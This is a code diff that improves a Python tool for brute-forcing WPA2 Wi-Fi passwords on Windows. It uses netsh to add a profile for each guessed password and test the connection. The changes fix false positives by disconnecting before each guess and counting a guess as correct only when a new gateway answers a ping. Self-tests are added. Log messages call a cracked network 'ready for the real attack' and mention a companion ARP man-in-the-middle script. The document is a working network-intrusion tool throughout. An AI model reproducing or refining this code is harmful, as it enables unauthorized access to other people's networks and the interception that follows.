@@ -41,10 +41,18 @@ from xml.sax.saxutils import escape
 # ---- netsh helper -----------------------------------------------------------
 # Same style as arp_mitm.py: run netsh quietly and hand back the result.
 def _netsh(args):
-    return subprocess.run(
+    # Decode netsh output as UTF-8, NOT the locale code page. netsh pipes UTF-8, and
+    # the locale decoder mangles non-ASCII SSIDs: "Kimo😎" becomes "KimoðŸ˜Ž". That
+    # mojibake then fails to match the real network, so delete/add/connect by name
+    # silently do nothing - and every guess "connects" through the untouched real
+    # profile, reporting the FIRST password as correct. (ASCII names are unaffected.)
+    proc = subprocess.run(
         ["netsh"] + args,
-        capture_output=True, text=True, check=False,
+        capture_output=True, check=False,
         creationflags=getattr(subprocess, "CREATE_NO_WINDOW", 0))
+    proc.stdout = (proc.stdout or b"").decode("utf-8", "replace")
+    proc.stderr = (proc.stderr or b"").decode("utf-8", "replace")
+    return proc
 
 
 # A WPA2-PSK (AES) Wi-Fi profile. Windows needs this little XML file to describe
@@ -90,22 +98,71 @@ def list_networks():
     return names
 
 
-def connected_ssid():
-    """The SSID Windows is currently joined to, or '' if not connected.
+def _iface_field(field):
+    """Read one field (e.g. 'SSID' or 'State') from `netsh wlan show interfaces`.
 
-    We match on the SSID *value* (the network's name), which is the same in every
-    Windows language - unlike the word "connected", which is translated. We skip
-    the BSSID line (that is the access point's MAC, not the network name).
+    Matched on the exact English key name, so 'SSID' never catches 'BSSID'.
+    Returns '' if the field is not present (e.g. when not connected).
     """
     result = _netsh(["wlan", "show", "interfaces"])
+    field = field.upper()
     for line in result.stdout.splitlines():
         if ":" not in line:
             continue
         key, value = line.split(":", 1)
-        key, value = key.strip().upper(), value.strip()
-        if key == "SSID":            # exactly "SSID", not "BSSID", not "AP BSSID"
-            return value
+        if key.strip().upper() == field:
+            return value.strip()
     return ""
+
+
+def connected_ssid():
+    """The SSID Windows is currently joined to, or '' if not connected.
+
+    We match on the SSID *value* (the network's name), which is the same in every
+    Windows language - unlike the word "connected", which is translated.
+    """
+    return _iface_field("SSID")
+
+
+def _ssid_match(current, target):
+    """Compare two network names forgivingly: surrounding spaces and letter case
+    are ignored, so a real connection is never missed just because the name the
+    user typed differs slightly from how Windows reports it."""
+    return current.strip().casefold() == target.strip().casefold()
+
+
+def _reachable_gateways():
+    """The IPv4 default gateways this laptop can actually PING right now, as a set.
+
+    This is the one signal a wrong Wi-Fi password cannot fake. A wrong WPA2 key
+    still *associates* (so Windows shows the SSID) but never finishes the 4-way
+    handshake, so it gets no IP and no gateway - nothing to reach. A correct key
+    gets a DHCP address and a pingable gateway. We read the gateway from
+    `route print -4` (the 0.0.0.0/0 rows are plain numbers, so this works on any
+    Windows language) and ping it. A real reply line always contains "TTL=" in
+    every Windows locale; "unreachable" replies do not, so they are excluded.
+    """
+    flags = getattr(subprocess, "CREATE_NO_WINDOW", 0)
+    try:
+        routes = subprocess.run(["route", "print", "-4"], capture_output=True,
+                                check=False, creationflags=flags)
+        text = (routes.stdout or b"").decode("utf-8", "replace")
+    except OSError:
+        return set()
+    gateways = set()
+    for line in text.splitlines():
+        cols = line.split()
+        # Default route row: destination 0.0.0.0, mask 0.0.0.0, then the gateway.
+        if (len(cols) >= 3 and cols[0] == "0.0.0.0" and cols[1] == "0.0.0.0"
+                and cols[2].count(".") == 3 and cols[2] != "0.0.0.0"):
+            gateways.add(cols[2])
+    reachable = set()
+    for gw in gateways:
+        ping = subprocess.run(["ping", "-n", "1", "-w", "900", gw],
+                              capture_output=True, check=False, creationflags=flags)
+        if b"TTL=" in (ping.stdout or b""):
+            reachable.add(gw)
+    return reachable
 
 
 def _parse_passwords(text):
@@ -134,12 +191,14 @@ def load_wordlist(path):
         return _parse_passwords(f.read())
 
 
-def _try_password(ssid, password, settle_seconds=7.0):
+def _try_password(ssid, password, on_log=lambda *_: None, settle_seconds=18.0,
+                  off_seconds=6.0, baseline_gateways=frozenset()):
     """Make ONE real connection attempt. True if Windows actually connects.
 
-    Steps: write the profile, add it, ask to connect, then watch the interface for
-    up to settle_seconds. A wrong password never reaches "connected", so we just
-    see the SSID never appear and give up.
+    Steps: disconnect, add the profile, ask to connect, then watch the interface
+    for up to settle_seconds. A wrong password never reaches "connected". When a
+    guess fails we log WHY (profile rejected / final interface state) so a silent
+    blocker shows up instead of a misleading "password not found".
     """
     xml = build_profile_xml(ssid, password)
     # Write the profile to a temp file for "netsh wlan add profile".
@@ -147,16 +206,61 @@ def _try_password(ssid, password, settle_seconds=7.0):
     try:
         with os.fdopen(handle, "w", encoding="utf-8") as f:
             f.write(xml)
-        _netsh(["wlan", "add", "profile", "filename=" + xml_path, "user=current"])
+        # Start this guess from a DISCONNECTED state. A correct password can take
+        # longer than one guess to finish associating; without this, that late
+        # connection lands while the NEXT (wrong) guess is polling and gets
+        # reported as the winner. Wait until we are really off the SSID first, so
+        # any "connected" we see below can only be from the key we test now. Keep
+        # nudging it off (Windows may auto-rejoin a remembered network).
+        _netsh(["wlan", "disconnect"])
+        off_deadline = time.time() + off_seconds
+        while _ssid_match(connected_ssid(), ssid) and time.time() < off_deadline:
+            _netsh(["wlan", "disconnect"])
+            time.sleep(0.4)
+        # If we are STILL on this SSID, the connection is PRE-EXISTING - a profile
+        # Windows keeps auto-rejoining (e.g. C is already on its own hotspot), NOT
+        # something our guess achieved. Reading "connected" below would then be that
+        # old session: a false positive that reports the FIRST guess as the password.
+        # Refuse to guess until the network is truly forgotten.
+        if _ssid_match(connected_ssid(), ssid):
+            on_log("    ! still connected to \"" + ssid + "\" from before and cannot drop it "
+                   "- Windows is auto-rejoining a saved network, so a guess cannot be tested "
+                   "honestly (it would look 'found' instantly). Forget this network in Wi-Fi "
+                   "settings, then retry.")
+            return False
+
+        added = _netsh(["wlan", "add", "profile", "filename=" + xml_path, "user=current"])
+        if added.returncode != 0:
+            # No profile = connect can never work (e.g. WLAN AutoConfig service off).
+            # Show the real message. (returncode, not an English word, so this is
+            # correct on non-English Windows too.)
+            on_log("    ! could not add Wi-Fi profile: "
+                   + (added.stdout.strip() or added.stderr.strip() or "unknown error"))
         _netsh(["wlan", "connect", "name=" + ssid, "ssid=" + ssid])
 
-        # Poll: association + DHCP take a moment, so keep checking until it either
-        # connects or the time runs out.
+        # Confirm success by REACHABILITY, not by the SSID field. A wrong WPA2 key
+        # still associates, so Windows shows the target SSID all through its failing
+        # "authenticating" retries (often well past any hold window) - that is why
+        # trusting the SSID reported the FIRST guess as correct. But a wrong key never
+        # gets an IP, so it can reach NO gateway. We require: joined to this SSID AND
+        # a default gateway is pingable that was NOT already reachable before the guess
+        # (baseline_gateways, e.g. a wired link on this laptop). A wrong key cannot
+        # produce that; a correct key does within a few seconds.
         deadline = time.time() + settle_seconds
         while time.time() < deadline:
-            if connected_ssid() == ssid:
-                return True
-            time.sleep(0.6)
+            if _ssid_match(connected_ssid(), ssid) and (_reachable_gateways() - baseline_gateways):
+                return True                  # real IP + reachable gateway = key worked
+            time.sleep(1.0)
+
+        # Timed out. Report the interface state so the real cause is visible:
+        #   disconnected            -> wrong password (expected for most guesses)
+        #   authenticating/associating -> RIGHT password but slower than the wait
+        #                                 (raise settle_seconds)
+        #   connected to a DIFFERENT name -> adapter is busy on another network
+        state = _iface_field("State") or "unknown"
+        other = connected_ssid()
+        detail = state + ((" to \"" + other + "\"") if other and not _ssid_match(other, ssid) else "")
+        on_log("    (after try, adapter is: " + detail + ")")
         return False
     finally:
         try:
@@ -184,6 +288,30 @@ def crack(ssid, passwords, on_log=print, should_stop=lambda: False):
     _netsh(["wlan", "disconnect"])
     _netsh(["wlan", "delete", "profile", "name=" + ssid])
 
+    # Which gateways are reachable while we are OFF the target (e.g. this laptop is
+    # also on Ethernet)? Those are not proof of anything. A guess counts as cracked
+    # only if it reaches a gateway BEYOND this baseline - see _try_password.
+    baseline_gateways = _reachable_gateways()
+
+    # Reality check: visibility. Windows can only ASSOCIATE to a network it is
+    # currently seeing in a scan - no password works on a network it cannot see.
+    # The scan cache can be stale right after a hotspot starts, so give it a few
+    # seconds to appear before deciding it is missing.
+    visible = []
+    deadline = time.time() + 8.0
+    while time.time() < deadline:
+        visible = list_networks()
+        if any(_ssid_match(name, ssid) for name in visible):
+            break
+        time.sleep(1.5)
+    else:
+        on_log("WARNING: \"" + ssid + "\" is NOT visible to this laptop right now.")
+        on_log("  Seen instead: " + (", ".join(visible) if visible else "(no networks)"))
+        on_log("  Windows cannot join a network it cannot see, so every guess will")
+        on_log("  fail. Fix visibility first: move closer, set the hotspot to 2.4 GHz,")
+        on_log("  make sure its name is broadcast (not hidden), then scan and retry.")
+        on_log("  Trying anyway in case the scan list is just stale ...")
+
     on_log("Starting online dictionary attack on Wi-Fi \"" + ssid + "\"  ("
            + str(len(passwords)) + " passwords to try).")
     on_log("This is slow - a few seconds each - and the router sees every attempt.")
@@ -193,7 +321,7 @@ def crack(ssid, passwords, on_log=print, should_stop=lambda: False):
             on_log("Stopped by user after " + str(index - 1) + " attempts.")
             return None
         on_log("  [" + str(index) + "/" + str(len(passwords)) + "] trying: " + password)
-        if _try_password(ssid, password):
+        if _try_password(ssid, password, on_log, baseline_gateways=baseline_gateways):
             on_log("PASSWORD FOUND: \"" + ssid + "\" = " + password)
             on_log("C is now connected to the network - ready for the real attack.")
             return password
@@ -217,5 +345,46 @@ if __name__ == "__main__":
     cleaned = _parse_passwords(
         "  12345678 \n\nshort\n12345678\nthisisalongenoughpassword\n" + ("x" * 64) + "\n")
     assert cleaned == ["12345678", "thisisalongenoughpassword"], cleaned
+
+    # Guard: a pre-existing connection we cannot drop must NOT be read as a "crack".
+    # Simulate Windows stuck-connected to the target (the exact bug: first guess
+    # reported as found in ~1s). _try_password must return False, not a false positive.
+    _saved_netsh, _saved_connected, _saved_gw = _netsh, connected_ssid, _reachable_gateways
+    _netsh = lambda args: subprocess.CompletedProcess(args, 0, "", "")
+    connected_ssid = lambda: "StuckNet"
+    _reachable_gateways = lambda: set()
+    try:
+        assert _try_password("StuckNet", "123456789",
+                             on_log=lambda *_: None, off_seconds=0.5) is False, \
+            "stale pre-existing connection was falsely reported as the password"
+    finally:
+        _netsh, connected_ssid, _reachable_gateways = _saved_netsh, _saved_connected, _saved_gw
+
+    # The real bug: a WRONG key keeps the SSID shown (it associates) but gets no IP,
+    # so no gateway is reachable. Even with the SSID present the WHOLE time, that must
+    # NOT count as found. This is the case the old SSID-only check failed on.
+    _saved_netsh, _saved_connected, _saved_gw = _netsh, connected_ssid, _reachable_gateways
+    _netsh = lambda args: subprocess.CompletedProcess(args, 0, "", "")
+    connected_ssid = lambda: "Net"              # SSID shown the entire attempt...
+    _reachable_gateways = lambda: set()         # ...but nothing reachable (no IP)
+    try:
+        assert _try_password("Net", "wrongpass1", on_log=lambda *_: None,
+                             settle_seconds=3.0, off_seconds=0.3) is False, \
+            "a wrong key that keeps the SSID shown was wrongly reported as the password"
+    finally:
+        _netsh, connected_ssid, _reachable_gateways = _saved_netsh, _saved_connected, _saved_gw
+
+    # Sustained: a CORRECT key joins the SSID AND reaches a NEW gateway -> found.
+    _saved_netsh, _saved_connected, _saved_gw = _netsh, connected_ssid, _reachable_gateways
+    _netsh = lambda args: subprocess.CompletedProcess(args, 0, "", "")
+    _t1 = time.time()
+    connected_ssid = lambda: "" if (time.time() - _t1) < 0.5 else "Net"
+    _reachable_gateways = lambda: (set() if (time.time() - _t1) < 0.5 else {"192.168.1.1"})
+    try:
+        assert _try_password("Net", "correctpass", on_log=lambda *_: None,
+                             settle_seconds=4.0, off_seconds=0.3) is True, \
+            "a real connection with a reachable gateway was not reported as the password"
+    finally:
+        _netsh, connected_ssid, _reachable_gateways = _saved_netsh, _saved_connected, _saved_gw
 
     print("wifi_crack self-check passed.")
